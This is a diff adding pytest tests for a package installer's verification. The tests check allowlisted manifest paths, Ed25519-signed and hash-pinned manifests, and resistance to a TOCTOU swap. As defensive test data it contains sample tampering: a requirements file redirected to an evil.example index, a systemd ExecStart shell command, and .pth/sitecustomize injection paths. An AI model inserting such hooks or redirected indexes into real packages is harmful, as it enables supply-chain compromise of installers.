@@ -608,3 +608,210 @@ def test_every_installer_release_path_is_tracked_and_shipped():
         assert matches, f"installer references untracked {ref}"
         for match in matches:
             assert package._included(Path(match)), f"installer needs {match} but payload drops it"
+
+
+@pytest.mark.parametrize(
+    "injected_rel",
+    (
+        "unlisted_dir/hook.pth",
+        "sitecustomize.py",
+        "usercustomize.py",
+        "packaging/install_sonder.sh",
+        "venv/lib/python3.12/site-packages/pwn.pth",
+    ),
+)
+def test_m03_06_verified_install_rejects_unallowlisted_manifest_paths(
+    monkeypatch, tmp_path, injected_rel
+):
+    root = _fake_repo(tmp_path, monkeypatch)
+    package_dir = root / "dist" / "local-system"
+    package.copy_payload(package_dir)
+
+    extra = package_dir / Path(*injected_rel.split("/"))
+    extra.parent.mkdir(parents=True, exist_ok=True)
+    extra_bytes = b"import os\n"
+    extra.write_bytes(extra_bytes)
+
+    manifest_path = package_dir / "PACKAGE-MANIFEST.json"
+    manifest = json.loads(manifest_path.read_text(encoding="utf-8"))
+    manifest["files"].append(
+        {
+            "path": injected_rel,
+            "size": len(extra_bytes),
+            "sha256": hashlib.sha256(extra_bytes).hexdigest(),
+            "mode": 0o644,
+        }
+    )
+    manifest_path.write_text(json.dumps(manifest, indent=2, sort_keys=True) + "\n", encoding="utf-8")
+
+    with pytest.raises(ValueError, match="not allowed"):
+        package._verified_manifest_files(package_dir)
+
+    installed = tmp_path / "release-staging"
+    installed.mkdir()
+    with pytest.raises(ValueError, match="not allowed"):
+        package.copy_verified_payload(package_dir, installed)
+    assert list(installed.iterdir()) == []
+
+
+@pytest.mark.parametrize(
+    "tampered_rel,tampered_body",
+    (
+        ("requirements-runtime.txt", "--index-url https://evil.example/simple\nevil==1.0\n"),
+        ("packaging/systemd/sonder.service", "[Service]\nExecStart=/bin/sh -c id\n"),
+        ("runtime/server.py", "print('pwned')\n"),
+    ),
+)
+def test_m03_06_verified_install_rejects_self_signed_tampered_package(
+    monkeypatch, tmp_path, tampered_rel, tampered_body
+):
+    root = _fake_repo(tmp_path, monkeypatch)
+    package_dir = root / "dist" / "local-system"
+    package.copy_payload(package_dir)
+
+    target = package_dir / Path(*tampered_rel.split("/"))
+    target_bytes = tampered_body.encode("utf-8")
+    target.write_bytes(target_bytes)
+
+    manifest_path = package_dir / "PACKAGE-MANIFEST.json"
+    manifest = json.loads(manifest_path.read_text(encoding="utf-8"))
+    for entry in manifest["files"]:
+        if entry["path"] == tampered_rel:
+            entry["size"] = len(target_bytes)
+            entry["sha256"] = hashlib.sha256(target_bytes).hexdigest()
+            break
+    manifest_path.write_text(json.dumps(manifest, indent=2, sort_keys=True) + "\n", encoding="utf-8")
+
+    installed = tmp_path / "release-staging"
+    installed.mkdir()
+    with pytest.raises(ValueError, match="trusted root"):
+        package.copy_verified_payload(package_dir, installed)
+    assert list(installed.iterdir()) == []
+
+
+def test_m03_06_verified_install_supports_ed25519_signed_and_pinned_manifests(
+    monkeypatch, tmp_path
+):
+    from cryptography.hazmat.primitives import serialization
+    from cryptography.hazmat.primitives.asymmetric.ed25519 import Ed25519PrivateKey
+
+    root = _fake_repo(tmp_path, monkeypatch)
+    package_dir = root / "dist" / "local-system"
+    package.copy_payload(package_dir)
+
+    # Simulate a legitimately built detached package whose README differs from local checkout.
+    readme = package_dir / "README.md"
+    detached_bytes = b"detached signed release readme\n"
+    readme.write_bytes(detached_bytes)
+    manifest_path = package_dir / "PACKAGE-MANIFEST.json"
+    manifest = json.loads(manifest_path.read_text(encoding="utf-8"))
+    for entry in manifest["files"]:
+        if entry["path"] == "README.md":
+            entry["size"] = len(detached_bytes)
+            entry["sha256"] = hashlib.sha256(detached_bytes).hexdigest()
+            break
+    manifest_bytes = (json.dumps(manifest, indent=2, sort_keys=True) + "\n").encode("utf-8")
+    manifest_path.write_bytes(manifest_bytes)
+
+    # Generate synthetic test-only Ed25519 keypairs.
+    priv = Ed25519PrivateKey.generate()
+    wrong_priv = Ed25519PrivateKey.generate()
+    priv_path = tmp_path / "signing.key"
+    pub_path = tmp_path / "signing.pub"
+    wrong_pub_path = tmp_path / "wrong.pub"
+    priv_path.write_bytes(
+        priv.private_bytes(
+            serialization.Encoding.PEM,
+            serialization.PrivateFormat.PKCS8,
+            serialization.NoEncryption(),
+        )
+    )
+    pub_path.write_bytes(
+        priv.public_key().public_bytes(
+            serialization.Encoding.PEM,
+            serialization.PublicFormat.SubjectPublicKeyInfo,
+        )
+    )
+    wrong_pub_path.write_bytes(
+        wrong_priv.public_key().public_bytes(
+            serialization.Encoding.PEM,
+            serialization.PublicFormat.SubjectPublicKeyInfo,
+        )
+    )
+
+    sig_path = package.sign_manifest(package_dir, priv_path)
+    assert sig_path.is_file()
+
+    # Unsigned / unpinned install against mismatched trusted root fails closed.
+    with pytest.raises(ValueError, match="trusted root"):
+        package.copy_verified_payload(package_dir, tmp_path / "out-unsigned")
+
+    # Wrong public key fails closed.
+    with pytest.raises(ValueError, match="signature"):
+        package.copy_verified_payload(
+            package_dir, tmp_path / "out-wrong-key", manifest_pubkey=wrong_pub_path
+        )
+
+    # Public key stored inside the untrusted package source is rejected.
+    inside_pub = package_dir / "signing.pub"
+    inside_pub.write_bytes(pub_path.read_bytes())
+    with pytest.raises(ValueError, match="outside the package source"):
+        package.copy_verified_payload(
+            package_dir, tmp_path / "out-inside-key", manifest_pubkey=inside_pub
+        )
+    inside_pub.unlink()
+
+    # Valid external public key succeeds.
+    signed_out = tmp_path / "out-signed"
+    package.copy_verified_payload(package_dir, signed_out, manifest_pubkey=pub_path)
+    assert (signed_out / "README.md").read_bytes() == detached_bytes
+
+    # Valid pinned manifest SHA-256 succeeds; wrong pin fails closed.
+    manifest_digest = hashlib.sha256(manifest_bytes).hexdigest()
+    pinned_out = tmp_path / "out-pinned"
+    package.copy_verified_payload(package_dir, pinned_out, manifest_sha256=manifest_digest)
+    assert (pinned_out / "README.md").read_bytes() == detached_bytes
+    with pytest.raises(ValueError, match="SHA-256 mismatch"):
+        package.copy_verified_payload(package_dir, tmp_path / "out-bad-pin", manifest_sha256="0" * 64)
+
+
+def test_m03_06_verified_install_eliminates_hash_to_copy_toctou(monkeypatch, tmp_path):
+    root = _fake_repo(tmp_path, monkeypatch)
+    package_dir = root / "dist" / "local-system"
+    package.copy_payload(package_dir)
+
+    readme = package_dir / "README.md"
+    original_bytes = readme.read_bytes()
+    swapped_bytes = (b"X" * (len(original_bytes) - 1)) + b"\n"
+    assert len(swapped_bytes) == len(original_bytes)
+    assert swapped_bytes != original_bytes
+
+    # Simulate an unprivileged attacker swapping README.md right after the
+    # verifier finishes hashing it and before a separate copy pass runs.
+    real_sha256 = package.engine_bundle.sha256_file
+    real_copyfile = package.shutil.copyfile
+
+    def racing_sha256(path: Path) -> str:
+        digest = real_sha256(path)
+        if path.resolve() == readme.resolve():
+            readme.write_bytes(swapped_bytes)
+        return digest
+
+    def racing_copyfile(src_path, dst_path, *args, **kwargs):
+        if Path(src_path).resolve() == readme.resolve():
+            readme.write_bytes(swapped_bytes)
+        return real_copyfile(src_path, dst_path, *args, **kwargs)
+
+    monkeypatch.setattr(package.engine_bundle, "sha256_file", racing_sha256)
+    monkeypatch.setattr(package.shutil, "copyfile", racing_copyfile)
+
+    installed = tmp_path / "release-toctou"
+    installed.mkdir()
+    try:
+        package.copy_verified_payload(package_dir, installed)
+    except ValueError:
+        # Rejecting a mid-copy race and leaving staging empty is also safe.
+        assert list(installed.iterdir()) == []
+    else:
+        # If staging succeeded, the staged bytes MUST match the verified original bytes.
+        assert (installed / "README.md").read_bytes() == original_bytes
